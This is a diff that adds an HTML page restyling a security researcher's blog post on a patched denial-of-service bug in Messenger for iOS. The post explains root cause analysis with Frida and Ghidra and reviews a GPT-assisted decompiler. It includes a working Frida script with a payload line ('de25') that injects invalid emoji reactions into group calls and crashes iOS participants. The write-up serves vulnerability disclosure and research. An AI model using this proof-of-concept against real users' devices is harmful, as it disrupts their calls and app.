@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Messenger Group Call DoS for iOS | Signal 11</title>
+<meta name="description" content="Signal 11 Research by Luke McLaren — reverse engineering, iOS, Android, native code. Redesign concept; canonical s11research.com.">
+<style>
+
+:root{--bg:#030303;--ink:#f2efe9;--muted:#8a877f;--faint:#3a3a38;--red:#e63946;--line:#1d1d1b}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:17px/1.7 'Helvetica Neue',Arial,sans-serif}
+::selection{background:var(--red);color:#fff}
+a{color:var(--ink);text-decoration:none}a:hover{color:var(--red)}
+a:focus-visible{outline:2px solid var(--red);outline-offset:3px}
+.wrap{max-width:1120px;margin:0 auto;padding:0 28px 80px}
+.topbar{display:flex;justify-content:space-between;align-items:center;gap:20px;flex-wrap:wrap;padding:22px 0 0;
+font:600 11.5px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:2.4px;text-transform:uppercase;color:var(--muted)}
+.topbar .who{color:var(--ink)}
+.nav{display:flex;gap:22px;flex-wrap:wrap}
+.nav a{color:var(--muted)}.nav a:hover,.nav a[aria-current]{color:var(--ink)}
+.masthead{position:relative;padding:64px 0 0;overflow:hidden}
+.beak{position:absolute;right:-30px;top:34px;width:min(430px,52vw)}
+h1.site{position:relative;font-size:clamp(74px,15.5vw,176px);font-weight:800;line-height:.92;letter-spacing:-.045em;margin:0}
+h1.site .n{color:var(--red)}
+.redrule{height:4px;background:var(--red);margin:34px 0 18px}
+.tagline{display:flex;justify-content:space-between;gap:18px;flex-wrap:wrap;color:var(--muted);
+font:600 12px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:2.6px;text-transform:uppercase}
+.notice{color:var(--muted);font-size:13.5px;margin:54px 0 0;max-width:34em}
+.notice a{color:var(--ink);border-bottom:1px solid var(--red)}
+table.index{width:100%;border-collapse:collapse;margin-top:26px}
+table.index td{padding:21px 6px;border-bottom:1px solid var(--line);vertical-align:baseline}
+table.index tr:first-child td{border-top:1px solid var(--line)}
+td.no{color:var(--faint);font:600 12px 'SF Mono',Menlo,Consolas,monospace;width:52px}
+td.date{color:var(--muted);font:12.5px 'SF Mono',Menlo,Consolas,monospace;white-space:nowrap;width:130px;letter-spacing:.5px}
+td.ttl a{font-size:clamp(19px,2.6vw,25px);font-weight:600;letter-spacing:-.02em;line-height:1.25}
+td.kind{text-align:right;color:var(--muted);width:130px;
+font:600 11px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:2.4px;text-transform:uppercase}
+tbody tr{transition:background .15s}tbody tr:hover{background:#0a0a0a}
+tbody tr:hover td.no{color:var(--red)}
+.posthead{padding:58px 0 0}
+.beak-s{width:120px;display:block;margin-bottom:26px}
+.crumb{color:var(--muted);font:600 11.5px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:2.6px;text-transform:uppercase;margin:0 0 20px}
+h1.post{font-size:clamp(38px,6.4vw,68px);font-weight:800;line-height:1.02;letter-spacing:-.035em;margin:0;max-width:13em}
+.meta{color:var(--muted);margin:24px 0 0;font:600 12px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:2.2px;text-transform:uppercase}
+.meta a{border-bottom:1px solid var(--red)}
+article{max-width:700px;margin-top:8px;font-size:17.5px;color:#e6e2d8}
+article h2{font:700 13px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:3px;text-transform:uppercase;color:var(--ink);
+margin:3.2em 0 1.1em;padding-top:18px;border-top:1px solid var(--line)}
+article h2::before{content:"\25B6  ";color:var(--red);letter-spacing:0}
+article img{max-width:100%;height:auto;display:block;margin:26px 0;background:#fff}
+article code{font-family:'SF Mono',Menlo,Consolas,monospace;font-size:.85em;color:#ffb3ba}
+.code{background:#0a0a0a;border:1px solid var(--line);margin:22px 0;overflow-x:auto}
+.code pre{margin:0;padding:16px 18px;font:13.5px/1.6 'SF Mono',Menlo,Consolas,monospace;color:#cfcabf}
+.code code{color:#cfcabf}
+.next{margin-top:64px;display:flex;justify-content:space-between;gap:16px;flex-wrap:wrap;
+font:600 11.5px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:2.4px;text-transform:uppercase}
+footer{margin-top:70px;padding-top:18px;border-top:1px solid var(--line);color:var(--muted);
+display:flex;justify-content:space-between;gap:14px;flex-wrap:wrap;font:12px 'SF Mono',Menlo,Consolas,monospace;letter-spacing:1px}
+footer a{color:var(--ink)}
+@media(max-width:640px){td.date,td.no{display:none}td.kind{width:auto}.beak{opacity:.35}
+.masthead{padding-top:40px}table.index td{padding:17px 4px}}
+@media(prefers-reduced-motion:reduce){*{transition:none!important}}
+
+</style>
+</head>
+<body>
+<div class="wrap"><div class="topbar"><span class="who">Luke McLaren</span><nav class="nav" aria-label="Site"><a href="index.html" aria-current="page">Posts</a><a href="#">About</a><a href="#">Training</a><a href="#">Tools</a><a href="#">Presentations</a><a href="https://github.com/datalocaltmp">GitHub</a><a href="https://twitter.com/datalocaltmp">Twitter</a></nav></div><div class="posthead"><svg class="beak-s" viewBox="0 0 320 120" aria-hidden="true"><path d="M8 18 L312 58 L96 74 L150 104 L58 66 L8 62 Z" fill="#e63946"/></svg><p class="crumb"><a href="index.html">Signal 11</a> / Posts / reversing</p><h1 class="post">Messenger Group Call DoS for iOS</h1><div class="redrule"></div><p class="meta">Dec 11, 2024 &middot; reversing &middot; Luke McLaren &middot; <a href="https://s11research.com/posts/Messenger-Group-Call-DoS-for-iOS/">original</a></p></div><article><p>Messenger is used by hundreds of millions of people globally, and as of December 2023, it has adopted end-to-end encryption (E2EE) by default for chats and calls. However, when a group chat is created, it initially does not use E2EE. Interestingly, non-E2EE groups have access to certain features that are unavailable in their E2EE counterparts. One such feature, highlighted in this write-up, is the ability to send emoji reactions within group calls.</p><p>This write-up aims to illustrate the process of discovering a denial-of-service (DoS) bug that affects Messenger for iOS. The bug was originally identified in version 472.0.0, while the analysis was conducted on version 477.0.0 using an archived copy of the Messenger .ipa file installed via TrollStore. This issue has since been patched and is not present in the latest version of Messenger for iOS. However, installing older versions of Messenger can allow you to reproduce the bug.</p><h2>Group Call Emoji Reactions</h2><p>The ability to send emoji reactions in group calls is demonstrated in the GIF below. As shown, users can add a reaction to the video stream, which is displayed to the recipient in the top right corner.</p><p><a href="https://s11research.com/assets/media/emoji_example.gif"><img alt="emoji example" loading="lazy" src="https://s11research.com/assets/media/emoji_example.gif"/></a></p><p>A question we might ask ourselves is, <em>“How are these emojis transferred to the recipient’s device?”</em>. Through reverse engineering the Messenger APK with JADX and performing dynamic analysis with Frida (a detailed explanation of that process is beyond the scope of this write-up), it was discovered that two classes are responsible for sending emoji reactions:</p><div class="code"><pre><code>    com.facebook.rsys.reactions.gen.SendEmojiInputModel
+    com.facebook.rsys.reactions.gen.ReactionsApi$CProxy
+</code></pre></div><p>More specifically, the <code>ReactionApi$CProxy</code> class contains the <code>sendEmoji(SendEmojiInputModel emoji)</code> method, which is used to send an instance of the <code>SendEmojiInputModel</code> class. Using Frida, we can intercept calls to this function and extract the value of the emoji. The script to accomplish this is as follows:</p><code><div class="code"><pre>import frida
+import sys
+
+'''
+ * Requires an Android device running frida-server - Create a non-encrypted group call.
+ * React in the call with any emoji
+ * Note: Replace 'emulator-5554' with device serial number if not using emulator
+'''
+
+FRIDA_SCRIPT = """
+    var classFactory;
+    const classLoaders = Java.enumerateClassLoadersSync();
+    let SendEmojiInputModel = null;
+    let CProxy = null;
+    var CProxyInstance = null;
+
+	// Search all class loaders for SendEmojiInputModel and
+	// ReactionsApi$CProxy classes
+    for (const classLoader in classLoaders) {
+        try {
+            classLoaders[classLoader].findClass("com.facebook.rsys.reactions.gen.SendEmojiInputModel");
+            classLoaders[classLoader].findClass("com.facebook.rsys.reactions.gen.ReactionsApi$CProxy");
+
+            classFactory = Java.ClassFactory.get(classLoaders[classLoader]);
+            
+            SendEmojiInputModel = classFactory.use("com.facebook.rsys.reactions.gen.SendEmojiInputModel");
+            CProxy = classFactory.use("com.facebook.rsys.reactions.gen.ReactionsApi$CProxy");
+            
+            console.log('[+] Found SendEmojiInputModel Class - continue to send Emoji reaction.');
+            break;
+        } catch (e) {
+            // console.log( e);
+            continue;
+        }
+    }
+
+    CProxy["sendEmoji"].implementation = function (emoji) {
+		console.log('[+] Sending emoji reaction with value: ' + emoji.emojiId.value);
+		this["sendEmoji"](emoji);
+    };
+"""
+
+#replace 9B071FFAZ008YV with device id running frida
+session = frida.get_device("emulator-5554").attach("Messenger")
+script = session.create_script(FRIDA_SCRIPT)
+
+def on_message(message, data):
+    if('payload' in message):
+        print(message['payload'])
+    else:
+        print(message)
+
+script.on('message', on_message)
+script.load()
+sys.stdin.read()
+</pre></div></code><p>When we execute this script, we discover that the data being sent to the recipient is a string containing a hexadecimal representation of the emoji.</p><code><div class="code"><pre>(env) dev@Mac-mini emoji % python3 emoji_poc.py
+[+] Found SendEmojiInputModel Class - continue to send Emoji reaction.
+[+] Sending emoji reaction with value: '1f621'
+</pre></div></code><p><a href="https://s11research.com/assets/media/unicode.png"><img alt="unicode representation" loading="lazy" src="https://s11research.com/assets/media/unicode.png"/></a></p><h2>Invalid Reactions - DoS Bug</h2><p>Next, we should ask ourselves, <em>“What happens when we send a string that does not represent an emoji?”</em>. To explore this, we modify the Frida script to change the string to a value that does not correspond to any valid emoji—such as <code>de25</code>, or as shown in the video below, <code>F_fe0fACE_WITH_COLON_THREE</code>.</p><p>Note that the true explanation of what this string represents is slightly more nuanced. It is a value defined in Meta’s “EmoticonsList” and has been enumerated <a href="https://github.com/Crissov/unicode-proposals/issues/254">here</a>. However, for simplicity, it can be thought of as a hexadecimal representation of a Unicode character.</p><p>Adding the following lines above the <code>this["sendEmoji"](emoji)</code> call in the previously shown script replaces the emoji with an invalid input:</p><code><div class="code"><pre>var payload = 'de25';
+emoji.emojiId.value = payload;
+</pre></div></code><p>Using this new script to adjust the input, we send an emoji reaction in a group call and observe its effects on the iOS participant.</p><p> <video controls=""> <source src="https://s11research.com/assets/media/trigger.webm" type="video/webm"/> Your browser does not support the video tag. Here is a <a href="https://s11research.com/assets/media/trigger.webm">link to the video file</a> instead. </video></p><p>In the video, we see that the iOS participant’s Messenger app crashes. Using the console provided by Xcode, we observe the following log statement.</p><code><div class="code"><pre>*** Terminating app due to uncaught exception 'NSInvalidArgumentException', reason: '-[__NSCFString appendString:]: nil argument'
+
+*** First throw call stack:
+
+(0x180d07d0c 0x1984f8ee4 0x180e026a8 0x180da4374 0x180c90eb8 0x11cfcd628 0x103cd8c34 0x11d03de54 0x11c191b08 0x11b91b428 0x11b935708 0x11b93e6a4 0x11b93e5e4 0x180cb2988 0x180ce61a8 0x11b93dd6c 0x11b91c4b0 0x11b920e18 0x11b920de8 0x1026f2910 0x1026f28c4 0x1823f5cc8 0x180cb382c 0x180c84a64 0x180c7fec4 0x180c93240 0x1a1763988 0x18349341c 0x18322cb88 0x102248590 0x1024743d0)
+</pre></div></code><p>While this bug does not provide any remote memory corruption primitives that could enable RCE, it does cause a denial of service (DoS) for all iOS group call attendees. Note that while the sending Android device also crashes, this issue is limited to the sending device and does not affect any Android recipients. Next, let’s examine the stack trace and identify the root cause of the bug.</p><h2>Root Cause Analysis</h2><p>The stack trace included in the exception is our first point of investigation for root cause analysis. Initially, the stack trace does not include the module associated with the address. Using Frida, we can enumerate all modules loaded into the Messenger process and map these addresses ourselves. It’s important to perform this step before triggering the bug, as Address Space Layout Randomization (ASLR) shifts the base addresses.</p><ol><li>First, enumerate all the modules and save them to disk using the following:</li></ol><code><div class="code"><pre># python3 ./enumerate.py &gt; modules.json
+import frida
+import sys
+
+FRIDA_SCRIPT = """
+    send(Process.enumerateModules());
+"""
+
+session = frida.get_device("&lt;iOS UUID&gt;").attach("Messenger")
+script = session.create_script(FRIDA_SCRIPT)
+
+def on_message(message, data):
+    if('payload' in message):
+        print(message['payload'])
+    else:
+        print(message)
+
+script.on('message', on_message)
+script.load()
+sys.stdin.read()
+</pre></div></code><ol><li>Then, execute the following script, which includes our stack trace:</li></ol><code><div class="code"><pre># python3 ./find.py
+import json
+
+trace = [0x181f5fd0c,0x199750ee4,0x18205a6a8,0x181ffc374,0x181ee8eb8,0x11a8c5628,0x10424cc34,0x11a935e54,0x119a89b08,0x119213428,0x11922d708,0x1192366a4,0x1192365e4,0x181f0a988,0x181f3e1a8,0x119235d6c,0x1192144b0,0x119218e18,0x119218de8,0x102c66910,0x102c668c4,0x18364dcc8,0x181f0b82c,0x181edca64,0x181ed7ec4,0x181eeb240,0x1a29bb988,0x1846eb41c,0x184484b88,0x10275c590,0x102ac03d0]
+
+# Open and read the JSON file
+with open('modules.json', 'r') as file:
+    modules = json.load(file)
+
+for i, address in enumerate(trace):
+    for module in modules:
+        module_base = int(module['base'], base=16)
+        module_end = module_base + int(module['size'])
+        if address &gt;= module_base and address &lt;= module_end:
+            print('['+str(i)+'] address: ' + hex(address) + ' module: '+ module['name'] +' base: ' + module['base'])
+</pre></div></code><ol><li>Finally, we have a stack trace that associates the addresses with the various frameworks and libraries from the process.</li></ol><code><div class="code"><pre>[0] address: 0x181f5fd0c module: CoreFoundation base: 0x181ecd000
+[1] address: 0x199750ee4 module: libobjc.A.dylib base: 0x19973c000
+[2] address: 0x18205a6a8 module: CoreFoundation base: 0x181ecd000
+[3] address: 0x181ffc374 module: CoreFoundation base: 0x181ecd000
+[4] address: 0x181ee8eb8 module: CoreFoundation base: 0x181ecd000
+
+//Notable as the last call to a Messenger framework and associated with RTC functionality.
+[5] address: 0x11a8c5628 module: RTCAndSpark base: 0x118f30000
+
+[6] address: 0x10424cc34 module: LightSpeedCore base: 0x102b4c000
+[7] address: 0x11a935e54 module: RTCAndSpark base: 0x118f30000
+[8] address: 0x119a89b08 module: RTCAndSpark base: 0x118f30000
+[9] address: 0x119213428 module: RTCAndSpark base: 0x118f30000
+[10] address: 0x11922d708 module: RTCAndSpark base: 0x118f30000
+[11] address: 0x1192366a4 module: RTCAndSpark base: 0x118f30000
+[12] address: 0x1192365e4 module: RTCAndSpark base: 0x118f30000
+[13] address: 0x181f0a988 module: CoreFoundation base: 0x181ecd000
+[14] address: 0x181f3e1a8 module: CoreFoundation base: 0x181ecd000
+[15] address: 0x119235d6c module: RTCAndSpark base: 0x118f30000
+[16] address: 0x1192144b0 module: RTCAndSpark base: 0x118f30000
+[17] address: 0x119218e18 module: RTCAndSpark base: 0x118f30000
+[18] address: 0x119218de8 module: RTCAndSpark base: 0x118f30000
+[19] address: 0x102c66910 module: LightSpeedCore base: 0x102b4c000
+[20] address: 0x102c668c4 module: LightSpeedCore base: 0x102b4c000
+[21] address: 0x18364dcc8 module: Foundation base: 0x1835e1000
+[22] address: 0x181f0b82c module: CoreFoundation base: 0x181ecd000
+[23] address: 0x181edca64 module: CoreFoundation base: 0x181ecd000
+[24] address: 0x181ed7ec4 module: CoreFoundation base: 0x181ecd000
+[25] address: 0x181eeb240 module: CoreFoundation base: 0x181ecd000
+[26] address: 0x1a29bb988 module: GraphicsServices base: 0x1a29ba000
+[27] address: 0x1846eb41c module: UIKitCore base: 0x184206000
+[28] address: 0x184484b88 module: UIKitCore base: 0x184206000
+[29] address: 0x10275c590 module: Messenger base: 0x102758000
+[30] address: 0x102ac03d0 module: dyld base: 0x102aa8000
+</pre></div></code><p>Let’s examine the last call to a Messenger framework, which is #5 in the stack trace. Using the base address and some arithmetic, we determine that we should investigate offset <code>0x1995628</code> within the <code>RTCAndSpark</code> binary. To obtain this binary, we follow the process documented <a href="https://s11research.com/posts/iOS-App-Extraction/">here</a> to extract the Messenger .ipa file and load it into Ghidra using batch mode.</p><p>Once Ghidra processes the nested files, we decompile and analyze the <code>RTCAndSpark</code> binary. Knowing that <code>0x1995628</code> was the next instruction to execute before the crash, we observe that the previous instruction made a call to <code>appendString</code>, identifying it as the location of the bug.</p><p><a href="https://s11research.com/assets/media/bug_location.png"><img alt="bug location" loading="lazy" src="https://s11research.com/assets/media/bug_location.png"/></a></p><p>It appears the issue stems from a lack of validation to ensure that the input passed to <code>appendString</code> is not null. The input value is associated with a call to <code>strtol</code>, which converts the original emoji hex string into a long.</p><p>Upon reviewing the <code>RTCAndSpark</code> binary after the bug was reported and patched, we observe that the return value from <code>strtol</code> is now validated, and the <code>appendString</code> call is only executed if the value is non-zero. This update effectively resolves the DoS bug in Messenger for iOS by allowing invalid reactions to be silently handled.</p><p><a href="https://s11research.com/assets/media/patch_location.png"><img alt="patch location" loading="lazy" src="https://s11research.com/assets/media/patch_location.png"/></a></p><h2>Malimite - GPT Powered Analysis</h2><p>At the 7th edition of <em>Objective by the Sea</em>, a conference dedicated to macOS and iOS security, Laurie Wired introduced a new iOS decompilation tool called Malimite (available <a href="https://github.com/LaurieWired/Malimite">here</a>).</p><p><a href="https://s11research.com/assets/media/malimite.png"><img alt="malimite" loading="lazy" src="https://s11research.com/assets/media/malimite.png"/></a></p><p>Among its many features, one that particularly stood out to me was its ability to interface with GPT to improve the legibility of Ghidra’s decompiled Objective-C code. Always looking for ways to incorporate AI into my workflow, I saw this iOS-specific bug as a perfect opportunity to put the tool through its paces.</p><p>I first loaded the vulnerable version of Messenger and was greeted by the <code>info.plist</code> file, which contained all the entitlements and various other properties.</p><p><a href="https://s11research.com/assets/media/plist.png"><img alt="plist" loading="lazy" src="https://s11research.com/assets/media/plist.png"/></a></p><p>I could also then easily navigate to and review the <code>info.plist</code> associated with the <code>RTCAndSpark</code> framework, the framework containing the vulnerable function.</p><p><a href="https://s11research.com/assets/media/initial.png"><img alt="initial" loading="lazy" src="https://s11research.com/assets/media/initial.png"/></a></p><p>Using the <code>Classes</code> menu, I selected an obfuscated function that I thought was sufficiently complex and written in Objective-C. With the Function Assist feature, I was able to send the Ghidra output to GPT-4 (using a built-in prompt defined in Malimite), which resulted in the following:</p><p><a href="https://s11research.com/assets/media/first_analysis.png"><img alt="first analysis" loading="lazy" src="https://s11research.com/assets/media/first_analysis.png"/></a></p><p>The GPT-4 analysis worked quite well in making the code more legible, properly constructing allocations for both <code>NSMutableDictionary</code> and <code>FileUploadAttachment</code>. Unfortunately, the calls to <code>_objc_msgSend(...)</code> are wrapped in Messenger, which hindered the analysis.</p><p><a href="https://s11research.com/assets/media/wrapper.png"><img alt="wrapper" loading="lazy" src="https://s11research.com/assets/media/wrapper.png"/></a></p><p>Fortunately, you can edit the function to collapse these wrappers before sending it off to GPT-4, which improved the analysis results. Although I couldn’t find the obfuscated vulnerable functions within <code>RTCAndSpark</code> directly within Malimite, I was able to replace the contents of a donor function with the Ghidra output and send that off to GPT-4 for analysis.</p><p><a href="https://s11research.com/assets/media/bug_analysis.png"><img alt="bug analysis" loading="lazy" src="https://s11research.com/assets/media/bug_analysis.png"/></a></p><p>I was pleased with the GPT-4 output given the patched code. It clearly illustrated that there was a string being constructed from the emoji’s hex representation and that the call to <code>appendString</code> only occurred after the output of <code>strtol</code> had been validated.</p><p>All in all, I believe this tool represents an excellent starting point for something akin to JADX, as it’s purpose-built for analyzing .ipa files. The integration of GPT from the outset will set the tone for the project, and I look forward to seeing how it evolves within the community.</p></article><div class="next"><a href="index.html">&larr; All posts</a><a href="https://s11research.com/posts/Messenger-Group-Call-DoS-for-iOS/">Canonical original &rarr;</a></div><footer><span>v02 &mdash; raven-black minimal &middot; <a href="../versions/">back to versions</a></span><span>Signal 11 Research &middot; Luke McLaren &middot; canonical <a href="https://s11research.com/">s11research.com</a></span></footer></div>
+</body>
+</html>
